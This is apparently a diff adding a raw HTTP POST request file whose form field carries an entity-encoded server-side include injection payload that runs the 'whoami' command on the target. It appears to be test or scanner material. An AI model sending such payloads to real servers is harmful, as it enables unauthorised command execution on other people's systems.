@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 51
+Connection: close
+
+cmd=&#x3C;!-- #exec cmd=&#x22;whoami&#x22; --&#x3E;
